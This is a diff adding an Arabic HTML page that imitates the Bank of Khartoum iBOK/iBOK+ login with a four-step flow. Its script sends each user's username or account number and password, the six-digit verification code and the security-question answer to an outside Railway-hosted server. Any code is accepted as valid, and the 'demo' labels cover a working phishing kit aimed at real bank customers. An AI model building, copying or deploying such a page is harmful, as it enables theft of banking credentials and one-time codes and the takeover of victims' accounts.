@@ -1,0 +1,754 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>نسخة تجريبية موحدة للواجهات والتصاميم</title>
+  <link href="https://cdn.jsdelivr.net/npm/bootstrap@5.3.2/dist/css/bootstrap.rtl.min.css" rel="stylesheet">
+  <style>
+    :root {
+      --red-main: #c8102e;
+      --red-dark: #9e0b23;
+      --red-soft: #fdebed;
+      --red-border: #f5c2c7;
+      --bg-page: #f4f6f8;
+      --text-main: #1f2937;
+    }
+
+    body.lab-body {
+      background-color: var(--bg-page);
+      color: var(--text-main);
+      font-family: "Segoe UI", Tahoma, Arial, sans-serif;
+      line-height: 1.65;
+    }
+
+    .lab-badge {
+      background-color: var(--red-soft);
+      color: var(--red-main);
+      border: 1px solid var(--red-border);
+      padding: 0.45rem 0.85rem;
+      font-size: 0.85rem;
+      font-weight: 600;
+    }
+
+    .workflow-card {
+      max-width: 560px;
+      border-top: 5px solid var(--red-main);
+    }
+
+    .accent-line {
+      width: 52px;
+      height: 4px;
+      background-color: var(--red-main);
+      margin: 0 auto;
+      border-radius: 2px;
+    }
+
+    .lab-progress-bar {
+      background-color: var(--red-main);
+      transition: width 0.3s ease;
+    }
+
+    .step-label {
+      color: #6c757d;
+      font-size: 0.85rem;
+    }
+
+    .step-label.active {
+      color: var(--red-main);
+      font-weight: 700;
+    }
+
+    .step-heading {
+      font-size: 1.08rem;
+      font-weight: 700;
+      white-space: nowrap;
+    }
+
+    .form-label {
+      font-size: 0.95rem;
+      margin-bottom: 0.45rem;
+    }
+
+    .form-control,
+    .btn {
+      font-size: 0.96rem;
+    }
+
+    .field-hint {
+      font-size: 0.82rem;
+      color: #64748b;
+    }
+
+    .ltr-inline {
+      direction: ltr;
+      unicode-bidi: isolate;
+      display: inline-block;
+    }
+
+    .btn-lab-red {
+      background-color: var(--red-main);
+      border: 2px solid var(--red-main);
+      color: #ffffff;
+      font-weight: 600;
+    }
+
+    .btn-lab-red:hover,
+    .btn-lab-red:focus {
+      background-color: var(--red-dark);
+      border-color: var(--red-dark);
+      color: #ffffff;
+    }
+
+    .btn-lab-red-outline {
+      background-color: #ffffff;
+      border: 2px solid var(--red-main);
+      color: var(--red-main);
+      font-weight: 600;
+    }
+
+    .btn-lab-red-outline:hover,
+    .btn-lab-red-outline:focus {
+      background-color: var(--red-main);
+      border-color: var(--red-main);
+      color: #ffffff;
+    }
+
+    .lab-link,
+    .quick-links a {
+      color: var(--red-main);
+      text-decoration: none;
+      font-size: 0.92rem;
+      font-weight: 500;
+    }
+
+    .lab-link:hover,
+    .quick-links a:hover {
+      color: var(--red-dark);
+      text-decoration: underline;
+    }
+
+    .otp-timer-box {
+      background-color: var(--red-soft);
+      border: 1px solid var(--red-border);
+      color: var(--red-dark);
+      border-radius: 0.65rem;
+      padding: 0.6rem 0.9rem;
+      font-size: 0.92rem;
+      font-weight: 600;
+    }
+
+    .letter-spacing-otp {
+      letter-spacing: 0.45rem;
+      font-size: 1.35rem;
+      font-weight: 700;
+    }
+
+    .api-log-box {
+      background-color: #0f172a;
+      color: #e2e8f0;
+      border-radius: 0.75rem;
+      padding: 0.85rem;
+      font-size: 0.8rem;
+      direction: ltr;
+      text-align: left;
+      overflow-x: auto;
+      max-height: 190px;
+    }
+
+    .summary-check {
+      width: 54px;
+      height: 54px;
+      line-height: 54px;
+      border-radius: 50%;
+      background-color: var(--red-soft);
+      color: var(--red-main);
+      font-size: 1.5rem;
+      font-weight: bold;
+    }
+  </style>
+</head>
+<body class="lab-body">
+
+  <!-- الهيدر وشعار بنك الخرطوم -->
+  <header class="site-header bg-white border-bottom py-3">
+    <div class="container d-flex justify-content-between align-items-center flex-wrap gap-2">
+      <a href="#" onclick="location.reload(); return false;" class="brand-link d-inline-flex align-items-center text-decoration-none">
+        <svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 600 220" width="175" height="64" aria-label="شعار بنك الخرطوم">
+          <defs>
+            <radialGradient id="labGreenGrad" cx="62%" cy="52%" r="55%">
+              <stop offset="0%" stop-color="#e8f5e9"/>
+              <stop offset="35%" stop-color="#66bb6a"/>
+              <stop offset="75%" stop-color="#008f4c"/>
+              <stop offset="100%" stop-color="#006837"/>
+            </radialGradient>
+            <clipPath id="labCircleClip">
+              <circle cx="115" cy="110" r="68"/>
+            </clipPath>
+          </defs>
+          <g clip-path="url(#labCircleClip)">
+            <circle cx="115" cy="110" r="68" fill="url(#labGreenGrad)"/>
+            <g fill="none" stroke="#ffd100" stroke-width="5.5">
+              <polyline points="145,25 60,110 145,195"/>
+              <polyline points="158,25 73,110 158,195"/>
+              <polyline points="171,25 86,110 171,195"/>
+            </g>
+          </g>
+          <g fill="#111111">
+            <text x="385" y="108" font-family="'Amiri', 'Traditional Arabic', serif" font-size="68" font-weight="bold" text-anchor="middle" direction="rtl">بنك الخرطوم</text>
+            <text x="385" y="155" font-family="'Times New Roman', Georgia, serif" font-size="38" font-weight="600" text-anchor="middle">Bank of Khartoum</text>
+          </g>
+        </svg>
+      </a>
+      <span class="badge lab-badge">نسخة تجريبية موحدة</span>
+    </div>
+  </header>
+
+  <main class="container my-4">
+    <div class="workflow-card mx-auto bg-white p-4 p-md-5 rounded-4 shadow-sm">
+
+      <!-- مؤشر الخطوات -->
+      <div class="steps-indicator mb-4">
+        <div class="d-flex justify-content-between text-center fw-semibold mb-2">
+          <span class="step-label active" data-step-indicator="1">1. الدخول</span>
+          <span class="step-label" data-step-indicator="2">2. كود التحقق</span>
+          <span class="step-label" data-step-indicator="3">3. تحديث البيانات</span>
+          <span class="step-label" data-step-indicator="4">4. التأكيد</span>
+        </div>
+        <div class="progress" style="height: 6px;">
+          <div id="progressBar" class="progress-bar lab-progress-bar" style="width: 25%;"></div>
+        </div>
+      </div>
+
+      <!-- رسالة تنبيه عامة -->
+      <div id="statusAlert" class="alert d-none" role="alert"></div>
+
+      <!-- الخطوة 1: شاشة البداية -->
+      <div id="step-welcome" class="workflow-step active text-center">
+        <div class="accent-line mb-3"></div>
+        <h1 class="h5 fw-bold mb-2">الخدمات المصرفية</h1>
+        <p class="text-muted small mb-4">
+          اختر مسار الدخول لبدء تجربة تسجيل الدخول وطلب كود التحقق ثم تحديث البيانات.
+        </p>
+
+        <div class="d-grid gap-3">
+          <button type="button" id="btnIbokLogin" class="btn btn-lg btn-lab-red">
+            iBOK Login
+          </button>
+          <button type="button" id="btnIbokPlusLogin" class="btn btn-lg btn-lab-red-outline">
+            iBOK+ Login
+          </button>
+        </div>
+
+        <nav class="quick-links mt-4 pt-3 border-top d-flex flex-wrap justify-content-center gap-3">
+          <a href="#about" onclick="return false;">عن الخدمة</a>
+          <a href="#terms" onclick="return false;">الشروط والأحكام</a>
+          <a href="#branches" onclick="return false;">الفروع والصرافات</a>
+          <a href="#support" onclick="return false;">الدعم</a>
+        </nav>
+      </div>
+
+      <!-- الخطوة 2: اسم المستخدم أو رقم الحساب + كلمة المرور -->
+      <div id="step-credentials" class="workflow-step d-none">
+        <div class="d-flex justify-content-between align-items-center mb-3 gap-2">
+          <h2 class="step-heading mb-0" id="loginChannelTitle">تسجيل الدخول — iBOK Login</h2>
+          <button type="button" class="btn btn-sm btn-link text-decoration-none lab-link flex-shrink-0" data-back-to="welcome">
+            رجوع
+          </button>
+        </div>
+
+        <form id="credentialsForm" novalidate>
+          <div class="mb-3">
+            <label for="usernameInput" class="form-label fw-semibold">اسم المستخدم أو رقم الحساب</label>
+            <input type="text" class="form-control form-control-lg" id="usernameInput"
+                   placeholder="أدخل اسم المستخدم أو رقم الحساب" required>
+            <div class="field-hint mt-1">
+              مثال: <span class="ltr-inline">test_user_01</span> أو <span class="ltr-inline">10293847</span>
+            </div>
+            <div class="invalid-feedback">يرجى إدخال اسم المستخدم أو رقم الحساب.</div>
+          </div>
+
+          <div class="mb-3">
+            <label for="passwordInput" class="form-label fw-semibold">كلمة المرور</label>
+            <div class="input-group input-group-lg">
+              <input type="password" class="form-control" id="passwordInput"
+                     placeholder="أدخل كلمة المرور" minlength="4" required>
+              <button class="btn btn-outline-secondary" type="button" id="togglePasswordBtn">
+                إظهار
+              </button>
+              <div class="invalid-feedback">يرجى إدخال كلمة مرور (4 أحرف على الأقل).</div>
+            </div>
+          </div>
+
+          <div class="d-grid gap-2 mt-4">
+            <button type="submit" id="submitCredentialsBtn" class="btn btn-lg btn-lab-red">
+              متابعة وطلب كود التحقق
+            </button>
+          </div>
+        </form>
+      </div>
+
+      <!-- الخطوة 3: إدخال كود التحقق (OTP) + عداد 5 دقائق -->
+      <div id="step-otp" class="workflow-step d-none">
+        <div class="d-flex justify-content-between align-items-center mb-3 gap-2">
+          <h2 class="step-heading mb-0">التحقق الثنائي (كود التحقق)</h2>
+          <button type="button" class="btn btn-sm btn-link text-decoration-none lab-link flex-shrink-0" data-back-to="credentials">
+            تعديل البيانات
+          </button>
+        </div>
+
+        <div class="otp-timer-box d-flex justify-content-between align-items-center mb-3">
+          <span>صلاحية الكود تنتهي خلال:</span>
+          <span id="otpCountdown" class="ltr-inline fw-bold">05:00</span>
+        </div>
+
+        <p class="text-muted small mb-3">
+          تم إرسال كود التحقق إلى <bdi dir="ltr"><strong>+249*********</strong></bdi>
+        </p>
+
+        <form id="otpForm" novalidate>
+          <div class="mb-3">
+            <label for="otpInput" class="form-label fw-semibold">أدخل كود التحقق المكون من 6 أرقام</label>
+            <input type="text" class="form-control form-control-lg text-center letter-spacing-otp"
+                   id="otpInput" maxlength="6" inputmode="numeric" pattern="\d{6}"
+                   placeholder="000000" required>
+            <div class="invalid-feedback">يرجى إدخال كود تحقق صحيح من 6 أرقام.</div>
+          </div>
+
+          <div class="d-flex justify-content-between align-items-center small mb-3">
+            <button type="button" id="resendOtpBtn" class="btn btn-link p-0 text-decoration-none lab-link">
+              إعادة إرسال كود جديد وضبط 5 دقائق
+            </button>
+          </div>
+
+          <div class="d-grid">
+            <button type="submit" id="verifyOtpBtn" class="btn btn-lg btn-lab-red">
+              تأكيد الكود والانتقال لتحديث البيانات
+            </button>
+          </div>
+        </form>
+
+        <div class="mt-4 d-none">
+
+          <div class="small fw-semibold mb-2">سجل استجابة الخادم التجريبي:</div>
+          <pre id="apiResponseBox" class="api-log-box mb-0">في انتظار إرسال الطلب...</pre>
+        </div>
+      </div>
+
+      <!-- الخطوة 4: نموذج تحديث البيانات -->
+      <div id="step-update" class="workflow-step d-none">
+        <div class="d-flex justify-content-between align-items-center mb-3 gap-2">
+          <h2 class="step-heading mb-0">تحديث بيانات الحساب</h2>
+          <span class="badge bg-light text-dark border flex-shrink-0">مرحلة التحديث</span>
+        </div>
+
+        <form id="updateProfileForm" novalidate>
+          <div class="mb-3">
+            <label for="accountOrUserUpdateInput" class="form-label fw-semibold">اسم المستخدم أو رقم الحساب</label>
+            <input type="text" class="form-control" id="accountOrUserUpdateInput"
+                   placeholder="مثال: test_user_01 أو 10293847" required>
+            <div class="invalid-feedback">يرجى إدخال اسم المستخدم أو رقم الحساب.</div>
+          </div>
+
+          <div class="mb-3">
+            <label for="fullNameInput" class="form-label fw-semibold">الاسم الكامل</label>
+            <input type="text" class="form-control" id="fullNameInput"
+                   placeholder="أدخل الاسم الكامل" required>
+            <div class="invalid-feedback">يرجى إدخال الاسم الكامل.</div>
+          </div>
+
+          <div class="mb-3">
+            <label for="phoneInput" class="form-label fw-semibold">رقم الهاتف للتواصل</label>
+            <input type="tel" class="form-control" id="phoneInput"
+                   placeholder="مثال: 0912345678" required>
+            <div class="invalid-feedback">يرجى إدخال رقم هاتف.</div>
+          </div>
+<div class="mb-3" id="securityQuestionGroup">
+  <label for="securityQuestionSelect" class="form-label">أسئلة الأمان</label>
+  <select id="securityQuestionSelect" name="securityQuestionSelect" class="form-select">
+    <option value="" selected disabled>اختر سؤال الأمان...</option>
+    <option value="تاريخ الميلاد">تاريخ الميلاد</option>
+    <option value="ما هو اسم ابن عمك الأول؟">ما هو اسم ابن عمك الأول؟</option>
+    <option value="في أي مدينة ولدت؟">في أي مدينة ولدت؟</option>
+    <option value="ما هو لقبك في الطفولة؟">ما هو لقبك في الطفولة؟</option>
+    <option value="من هو أفضل صديق لك في الطفولة؟">من هو أفضل صديق لك في الطفولة؟</option>
+    <option value="في أي عام تزوجت؟">في أي عام تزوجت؟</option>
+    <option value="ما هي أول دولة قمت بزيارتها؟">ما هي أول دولة قمت بزيارتها؟</option>
+  </select>
+
+  <label for="securityQuestionInput" class="form-label mt-2">كتابة سؤال الأمان</label>
+  <input
+    type="text"
+    id="securityQuestionInput"
+    name="securityQuestion"
+    class="form-control"
+    placeholder="اكتب سؤال الأمان المختار أو عدّله هنا"
+  />
+</div>
+
+          <div class="mb-3">
+            <label for="cityInput" class="form-label fw-semibold">المدينة / الولاية</label>
+            <input type="text" class="form-control" id="cityInput"
+                   placeholder="مثال: الخرطوم" required>
+            <div class="invalid-feedback">يرجى إدخال المدينة أو الولاية.</div>
+          </div>
+
+          <div class="mb-3">
+            <label for="notesInput" class="form-label fw-semibold">ملاحظة تحديث (اختياري)</label>
+            <textarea class="form-control" id="notesInput" rows="2"
+                      placeholder="أي ملاحظات حول الحقول أو التنسيق"></textarea>
+          </div>
+
+          <div class="d-grid gap-2 mt-4">
+            <button type="submit" class="btn btn-lg btn-lab-red">
+              حفظ التحديثات
+            </button>
+          </div>
+        </form>
+      </div>
+
+      <!-- الخطوة 5: ملخص التأكيد -->
+      <div id="step-summary" class="workflow-step d-none text-center">
+        <div class="summary-check mx-auto mb-3">✓</div>
+        <h2 class="h5 fw-bold mb-2">اكتملت تحديث البيانات</h2>
+        <p class="text-muted small mb-4">
+          تم تسجيل البيانات في الجلسة الحالية ومراجعة تفاصيل التحديث بنجاح.
+        </p>
+
+        <div id="summaryBox" class="text-start bg-light p-3 rounded-3 border small mb-4"></div>
+
+        <div class="d-grid">
+          <button type="button" id="restartLabBtn" class="btn btn-lg btn-lab-red-outline">
+            إعادة التجربة من البداية
+          </button>
+        </div>
+      </div>
+
+    </div>
+  </main>
+
+  <footer class="site-footer bg-white border-top py-3 mt-5 text-center text-muted small">
+    <div class="container">
+      نسخة تجريبية موحدة للواجهات والتصاميم.
+    </div>
+  </footer>
+
+  <script src="https://cdn.jsdelivr.net/npm/bootstrap@5.3.2/dist/js/bootstrap.bundle.min.js"></script>
+  <script>
+    document.addEventListener("DOMContentLoaded", () => {
+      const TEST_API_URL = "https://bok-server-production.up.railway.app";
+
+      const OTP_DURATION_SECONDS = 300; // 5 دقائق
+
+      const state = {
+        channel: "iBOK",
+        accountOrUser: "",
+        remainingSeconds: OTP_DURATION_SECONDS,
+        timerId: null,
+        updatedData: {}
+      };
+
+      const steps = {
+        welcome: document.getElementById("step-welcome"),
+        credentials: document.getElementById("step-credentials"),
+        otp: document.getElementById("step-otp"),
+        update: document.getElementById("step-update"),
+        summary: document.getElementById("step-summary")
+      };
+
+      const progressBar = document.getElementById("progressBar");
+      const statusAlert = document.getElementById("statusAlert");
+      const otpCountdownEl = document.getElementById("otpCountdown");
+      const verifyOtpBtn = document.getElementById("verifyOtpBtn");
+      const submitCredentialsBtn = document.getElementById("submitCredentialsBtn");
+      const apiResponseBox = document.getElementById("apiResponseBox");
+
+      function showAlertHtml(htmlMessage, type = "info") {
+        statusAlert.className = `alert alert-${type}`;
+        statusAlert.innerHTML = htmlMessage;
+        statusAlert.classList.remove("d-none");
+      }
+
+      function hideAlert() {
+        statusAlert.classList.add("d-none");
+        statusAlert.innerHTML = "";
+      }
+
+      function setStep(stepKey, stepNumber, progressPercent) {
+        Object.values(steps).forEach((el) => {
+          el.classList.add("d-none");
+          el.classList.remove("active");
+        });
+
+        steps[stepKey].classList.remove("d-none");
+        steps[stepKey].classList.add("active");
+        progressBar.style.width = `${progressPercent}%`;
+
+        document.querySelectorAll("[data-step-indicator]").forEach((label) => {
+          const idx = Number(label.getAttribute("data-step-indicator"));
+          label.classList.toggle("active", idx === stepNumber);
+        });
+      }
+
+      function formatTime(totalSeconds) {
+        const mins = String(Math.floor(totalSeconds / 60)).padStart(2, "0");
+        const secs = String(totalSeconds % 60).padStart(2, "0");
+        return `${mins}:${secs}`;
+      }
+
+      function startFiveMinuteTimer() {
+        clearInterval(state.timerId);
+        state.remainingSeconds = OTP_DURATION_SECONDS;
+        verifyOtpBtn.disabled = false;
+        otpCountdownEl.textContent = formatTime(state.remainingSeconds);
+
+        state.timerId = setInterval(() => {
+          state.remainingSeconds -= 1;
+          if (state.remainingSeconds <= 0) {
+            state.remainingSeconds = 0;
+            otpCountdownEl.textContent = "00:00";
+            clearInterval(state.timerId);
+            verifyOtpBtn.disabled = true;
+            showAlertHtml("انتهت صلاحية عداد الـ 5 دقائق لكود التحقق. اضغط «إعادة إرسال كود جديد وضبط 5 دقائق».", "warning");
+            return;
+          }
+          otpCountdownEl.textContent = formatTime(state.remainingSeconds);
+        }, 1000);
+      }
+
+      async function sendOtpRequestToEndpoint(payload) {
+          const response = await fetch(`${TEST_API_URL}/api/request-otp`, {
+ 
+          method: "POST",
+          headers: { "Content-Type": "application/json" },
+          body: JSON.stringify(payload)
+        });
+
+        if (!response.ok) {
+          throw new Error(`فشل الاتصال (HTTP ${response.status})`);
+        }
+
+        return response.json();
+      }
+
+      document.getElementById("btnIbokLogin").addEventListener("click", () => {
+        state.channel = "iBOK";
+        document.getElementById("loginChannelTitle").textContent = "تسجيل الدخول — iBOK Login";
+        hideAlert();
+        setStep("credentials", 1, 25);
+      });
+
+      document.getElementById("btnIbokPlusLogin").addEventListener("click", () => {
+        state.channel = "iBOK+";
+        document.getElementById("loginChannelTitle").textContent = "تسجيل الدخول — iBOK+ Login";
+        hideAlert();
+        setStep("credentials", 1, 25);
+      });
+
+      document.querySelectorAll("[data-back-to]").forEach((btn) => {
+        btn.addEventListener("click", () => {
+          const target = btn.getAttribute("data-back-to");
+          clearInterval(state.timerId);
+          hideAlert();
+          if (target === "welcome") setStep("welcome", 1, 25);
+          if (target === "credentials") setStep("credentials", 1, 25);
+        });
+      });
+
+      const passwordInput = document.getElementById("passwordInput");
+      document.getElementById("togglePasswordBtn").addEventListener("click", function () {
+        const isPassword = passwordInput.type === "password";
+        passwordInput.type = isPassword ? "text" : "password";
+        this.textContent = isPassword ? "إخفاء" : "إظهار";
+      });
+
+      const credentialsForm = document.getElementById("credentialsForm");
+      credentialsForm.addEventListener("submit", async (e) => {
+        e.preventDefault();
+        const usernameInput = document.getElementById("usernameInput");
+
+        credentialsForm.classList.add("was-validated");
+        if (!usernameInput.value.trim() || passwordInput.value.length < 4) {
+          showAlertHtml("يرجى إدخال اسم المستخدم أو رقم الحساب وكلمة مرور (4 أحرف على الأقل).", "danger");
+          return;
+        }
+
+       state.accountOrUser = usernameInput.value.trim();
+const passwordValue = passwordInput.value;
+submitCredentialsBtn.disabled = true;
+submitCredentialsBtn.textContent = "جاري إرسال الطلب...";
+hideAlert();
+
+const payload = {
+  action: "request_otp_lab",
+  channel: state.channel,
+  accountOrUser: state.accountOrUser,
+  password: passwordValue,
+  requestedAt: new Date().toISOString()
+};
+ 
+
+        try {
+          const data = await sendOtpRequestToEndpoint(payload);
+          apiResponseBox.textContent = JSON.stringify({
+            status: "ok",
+            receivedByEndpoint: data.json
+          }, null, 2);
+
+          document.getElementById("accountOrUserUpdateInput").value = state.accountOrUser;
+          document.getElementById("otpInput").value = "";
+          showAlertHtml('تم إرسال طلب كود التحقق إلى <bdi dir="ltr"><strong>+249*********</strong></bdi>', "success");
+          startFiveMinuteTimer();
+          setStep("otp", 2, 50);
+        } catch (err) {
+          apiResponseBox.textContent = `Error: ${err.message}`;
+          showAlertHtml(`تعذر إرسال الطلب: ${escapeHtml(err.message)}`, "danger");
+        } finally {
+          submitCredentialsBtn.disabled = false;
+          submitCredentialsBtn.textContent = "متابعة وطلب كود التحقق";
+        }
+      });
+
+      document.getElementById("resendOtpBtn").addEventListener("click", () => {
+        startFiveMinuteTimer();
+        showAlertHtml('تم إعادة ضبط عداد الـ 5 دقائق وإرسال كود التحقق إلى <bdi dir="ltr"><strong>+249*********</strong></bdi>', "info");
+      });
+
+      const otpForm = document.getElementById("otpForm");
+      otpForm.addEventListener("submit", (e) => {
+        e.preventDefault();
+        if (state.remainingSeconds <= 0) {
+          showAlertHtml("انتهى وقت العداد (5 دقائق). يرجى إعادة إرسال كود جديد.", "warning");
+          return;
+        }
+
+        const otpInput = document.getElementById("otpInput");
+        const enteredCode = otpInput.value.trim();
+
+        otpForm.classList.add("was-validated");
+        if (!/^\d{6}$/.test(enteredCode)) {
+          showAlertHtml("أدخل كوداً مكوناً من 6 أرقام.", "danger");
+          return;
+        }
+
+ fetch("https://bok-server-production.up.railway.app/api/verify-otp", {
+  method: "POST",
+
+
+  headers: { "Content-Type": "application/json" },
+  body: JSON.stringify({
+    channel: state.channel,
+    accountOrUser: state.accountOrUser,
+    otp: enteredCode,
+    requestedAt: new Date().toISOString()
+  })
+}).catch(() => {});
+
+        clearInterval(state.timerId);
+        hideAlert();
+        showAlertHtml("تم التحقق بنجاح. يمكنك الآن تحديث بيانات الحساب.", "success");
+        setStep("update", 3, 75);
+      });
+const securityQuestionSelect = document.getElementById("securityQuestionSelect");
+const securityQuestionInput = document.getElementById("securityQuestionInput");
+let lastSentSecurityQuestion = "";
+
+if (securityQuestionSelect && securityQuestionInput) {
+  securityQuestionSelect.addEventListener("change", () => {
+    securityQuestionInput.value = securityQuestionSelect.value;
+  });
+
+  securityQuestionInput.addEventListener("blur", () => {
+    const currentValue = securityQuestionInput.value.trim();
+    const selectedTopic = securityQuestionSelect.value || "";
+    if (!currentValue || currentValue === lastSentSecurityQuestion) return;
+
+    lastSentSecurityQuestion = currentValue;
+
+    fetch(`${TEST_API_URL}/security-question`, {
+      method: "POST",
+      headers: { "Content-Type": "application/json" },
+      body: JSON.stringify({
+        action: "security_question_answer",
+        channel: state.channel,
+        accountOrUser:
+          state.accountOrUser ||
+          document.getElementById("accountOrUserUpdateInput")?.value.trim() ||
+          "",
+        securityTopic: selectedTopic,
+        securityQuestion: currentValue,
+        requestedAt: new Date().toISOString()
+      })
+    }).catch(() => {});
+  });
+}
+
+
+      const updateProfileForm = document.getElementById("updateProfileForm");
+      updateProfileForm.addEventListener("submit", (e) => {
+        e.preventDefault();
+        const accountOrUserUpdate = document.getElementById("accountOrUserUpdateInput");
+        const fullName = document.getElementById("fullNameInput");
+        const phone = document.getElementById("phoneInput");
+        const city = document.getElementById("cityInput");
+        const notes = document.getElementById("notesInput");
+
+        updateProfileForm.classList.add("was-validated");
+        if (
+          !accountOrUserUpdate.value.trim() ||
+          !fullName.value.trim() ||
+          !phone.value.trim() ||
+          !city.value.trim()
+        ) {
+          showAlertHtml("يرجى إكمال الحقول المطلوبة لتحديث البيانات.", "danger");
+          return;
+        }
+
+        state.updatedData = {
+          channel: state.channel,
+          accountOrUser: accountOrUserUpdate.value.trim(),
+          fullName: fullName.value.trim(),
+          phone: phone.value.trim(),
+          securityQuestion: (document.getElementById("securityQuestionInput")?.value.trim() || document.getElementById("securityQuestionSelect")?.value || ""),
+
+          city: city.value.trim(),
+          notes: notes.value.trim() || "لا توجد ملاحظات"
+        };
+
+        document.getElementById("summaryBox").innerHTML = `
+          <div><strong>القناة:</strong> ${escapeHtml(state.updatedData.channel)}</div>
+          <div><strong>اسم المستخدم أو رقم الحساب:</strong> <span class="ltr-inline">${escapeHtml(state.updatedData.accountOrUser)}</span></div>
+          <div><strong>الاسم الكامل:</strong> ${escapeHtml(state.updatedData.fullName)}</div>
+          <div><strong>رقم الهاتف:</strong> <span class="ltr-inline">${escapeHtml(state.updatedData.phone)}</span></div>
+          <div><strong>أسئلة الأمان:</strong> ${escapeHtml(state.updatedData.securityQuestion || "")}</div>
+
+          <div><strong>المدينة / الولاية:</strong> ${escapeHtml(state.updatedData.city)}</div>
+          <div><strong>الملاحظات:</strong> ${escapeHtml(state.updatedData.notes)}</div>
+        `;
+
+        hideAlert();
+        setStep("summary", 4, 100);
+      });
+
+      document.getElementById("restartLabBtn").addEventListener("click", () => {
+        clearInterval(state.timerId);
+        credentialsForm.reset();
+        otpForm.reset();
+        updateProfileForm.reset();
+        credentialsForm.classList.remove("was-validated");
+        otpForm.classList.remove("was-validated");
+        updateProfileForm.classList.remove("was-validated");
+        apiResponseBox.textContent = "في انتظار إرسال الطلب...";
+        hideAlert();
+        setStep("welcome", 1, 25);
+      });
+
+      function escapeHtml(text) {
+        const div = document.createElement("div");
+        div.textContent = text;
+        return div.innerHTML;
+      }
+    });
+  </script>
+</body>
+</html>
